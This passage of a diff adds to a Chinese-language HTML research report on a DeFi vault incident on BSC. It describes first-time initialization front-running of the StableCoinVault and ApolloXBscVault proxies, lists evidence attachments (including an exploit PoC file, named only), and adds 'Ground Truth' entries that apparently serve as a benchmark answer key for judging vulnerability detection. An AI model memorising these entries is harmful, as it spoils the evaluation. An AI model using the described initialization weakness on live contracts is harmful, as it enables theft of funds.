+依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。
+
+补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。</p></details></section>
+<section data-record-type="attachments"><h2>研究附件</h2>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;flow-evidence.json&quot;,&quot;label&quot;:&quot;调用路径、原始 PoC 与交易日志核验记录&quot;,&quot;detail&quot;:&quot;保存三条正常路径、PoC 地址编码、真实交易的授权与转账日志，以及历史代理核验和复现执行范围。&quot;,&quot;path&quot;:&quot;assets/flow-evidence.json&quot;,&quot;sha256&quot;:&quot;a8b4b7ca82bd33c24cefcc9043a2fd4d41d941b146cbb317a03e5cb14e2a6e1c&quot;,&quot;source_origin&quot;:&quot;datasets/curated/content/supplemental-evidence/dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report/flow-evidence.json&quot;}"><a href="assets/flow-evidence.json">调用路径、原始 PoC 与交易日志核验记录</a><p>保存三条正常路径、PoC 地址编码、真实交易的授权与转账日志，以及历史代理核验和复现执行范围。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;ALP_exp.sol&quot;,&quot;label&quot;:&quot;ALP_exp.sol&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/ALP_exp.sol&quot;,&quot;sha256&quot;:&quot;51844aaf72e7315182e05e8d2c953c952d8e71e2cf72844cc55625bdedac4693&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/ALP_exp.sol&quot;}"><a href="assets/ALP_exp.sol">ALP_exp.sol</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;AggregationRouterV5.sol&quot;,&quot;label&quot;:&quot;AggregationRouterV5.sol&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/AggregationRouterV5.sol&quot;,&quot;sha256&quot;:&quot;48c1dddda518cce7744a75ed370748a4423284abd3fac66b61ce9603f88fb48d&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/AggregationRouterV5.sol&quot;}"><a href="assets/AggregationRouterV5.sol">AggregationRouterV5.sol</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;attack-receipt.json&quot;,&quot;label&quot;:&quot;attack-receipt.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/attack-receipt.json&quot;,&quot;sha256&quot;:&quot;d4ee625675163f2a3edf8c7bc6ed575101acc661b33f99d778a18ddaec94c5dc&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/attack-receipt.json&quot;}"><a href="assets/attack-receipt.json">attack-receipt.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;attack-retrieval.json&quot;,&quot;label&quot;:&quot;attack-retrieval.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/attack-retrieval.json&quot;,&quot;sha256&quot;:&quot;80afa32307c448627d326c73a106d41c75b8fa06ed158990d0e97d3032be8375&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/attack-retrieval.json&quot;}"><a href="assets/attack-retrieval.json">attack-retrieval.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;defihacklabs-readme.md&quot;,&quot;label&quot;:&quot;defihacklabs-readme.md&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/defihacklabs-readme.md&quot;,&quot;sha256&quot;:&quot;6e904fcc02a8c571f4fdcd4825a018c5ccc75e7731ad24e7c9185bebbee2fa1e&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/defihacklabs-readme.md&quot;}"><a href="assets/defihacklabs-readme.md">defihacklabs-readme.md</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;historical-implementation.json&quot;,&quot;label&quot;:&quot;historical-implementation.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/historical-implementation.json&quot;,&quot;sha256&quot;:&quot;9d40e719cf3d56ef4cfed35e92d21221da875c527cc9cd5a4cbb577b22c76b1a&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/historical-implementation.json&quot;}"><a href="assets/historical-implementation.json">historical-implementation.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;history-retrieval.json&quot;,&quot;label&quot;:&quot;history-retrieval.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/history-retrieval.json&quot;,&quot;sha256&quot;:&quot;835390364cdbd7b3baa00b45ca30f530b5a0e3bed9c881f96cb1722edb3abfd6&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/history-retrieval.json&quot;}"><a href="assets/history-retrieval.json">history-retrieval.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;proxy-sourcify.json&quot;,&quot;label&quot;:&quot;proxy-sourcify.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/proxy-sourcify.json&quot;,&quot;sha256&quot;:&quot;a0336e403c9bb5906d4793c22bab48f98a662d9a83d125e1a2725176706a6c53&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/proxy-sourcify.json&quot;}"><a href="assets/proxy-sourcify.json">proxy-sourcify.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;proxy-upgrade-events.json&quot;,&quot;label&quot;:&quot;proxy-upgrade-events.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/proxy-upgrade-events.json&quot;,&quot;sha256&quot;:&quot;33d36cc0ed2e48ab7163731915298bd5002aee09943e426884fea85b87b04c27&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/proxy-upgrade-events.json&quot;}"><a href="assets/proxy-upgrade-events.json">proxy-upgrade-events.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;retrieval.json&quot;,&quot;label&quot;:&quot;retrieval.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/retrieval.json&quot;,&quot;sha256&quot;:&quot;a02438da93b50ea92767d12da3b12cc49d71b6e7bab73ed7a6fe367f956f08d6&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/retrieval.json&quot;}"><a href="assets/retrieval.json">retrieval.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;router-sourcify.json&quot;,&quot;label&quot;:&quot;router-sourcify.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/router-sourcify.json&quot;,&quot;sha256&quot;:&quot;35008bece029463773ac2e820e2c74f193350654f0047bd3c82f132277af2f52&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/router-sourcify.json&quot;}"><a href="assets/router-sourcify.json">router-sourcify.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;site-review-input.json&quot;,&quot;label&quot;:&quot;site-review-input.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/site-review-input.json&quot;,&quot;sha256&quot;:&quot;e4f59ee6508d6d6d57bb8694452f8921852e0d01a134d6e5e28779f73d9606ea&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/site-review-input.json&quot;}"><a href="assets/site-review-input.json">site-review-input.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;source-verification.json&quot;,&quot;label&quot;:&quot;source-verification.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/source-verification.json&quot;,&quot;sha256&quot;:&quot;9c4cacc80a1ae0b66f08130900a36e6fa3538458b522e4f4b13ac289f350a381&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/source-verification.json&quot;}"><a href="assets/source-verification.json">source-verification.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;sourcify.json&quot;,&quot;label&quot;:&quot;sourcify.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/sourcify.json&quot;,&quot;sha256&quot;:&quot;45705dad016adee0e01e87764f0e518df880a51ebfde67800b6600217cee4674&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/sourcify.json&quot;}"><a href="assets/sourcify.json">sourcify.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+<article data-record-type="attachment" data-legacy-json="{&quot;file&quot;:&quot;standard-input.json&quot;,&quot;label&quot;:&quot;standard-input.json&quot;,&quot;detail&quot;:&quot;迁移自与本案关联的研究证据目录。&quot;,&quot;path&quot;:&quot;assets/standard-input.json&quot;,&quot;sha256&quot;:&quot;767050c1f5c9ce708e22f6509c84b67673ae9ab1683d6d59dbf90a2f9dbd689b&quot;,&quot;source_origin&quot;:&quot;datasets/curated/evidence/2026-10-21-stablecoinvault-source/standard-input.json&quot;}"><a href="assets/standard-input.json">standard-input.json</a><p>迁移自与本案关联的研究证据目录。</p></article>
+</section><!-- metadata-details:start -->
+<section id="metadata-details" data-record-type="metadata-details"><h2>结构化详情附件</h2><ul><li><a href="assets/source-records.json">来源与导入记录</a></li><li><a href="assets/fixed-version.json">修复版本调研详情</a></li><li><a href="assets/evaluation-reference.json">Judge 证据与审核详情</a></li></ul></section>
+<!-- metadata-details:end -->
+<section data-record-type="evaluation-reference-extension"><h2>人工确认新增 Ground Truth</h2><p>新增：AC-INIT-STABLECOIN-01。用户确认StableCoinVault代理首次配置抢占纳入GT</p><p>仅追加StableCoinVault代理的首次配置抢占，保留实现构造函数禁用初始化和实际代理窗口未知等条件；原V-1及源码保持。</p></section>
+<section data-record-type="evaluation-reference-extension"><h2>人工确认新增 Ground Truth</h2><p>新增：AC-INIT-APOLLO-VAULT-01。人工确认 ApolloXBscVault 底层业务代理的首次配置风险。</p><p>补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。</p></section>
+</article></body></html>
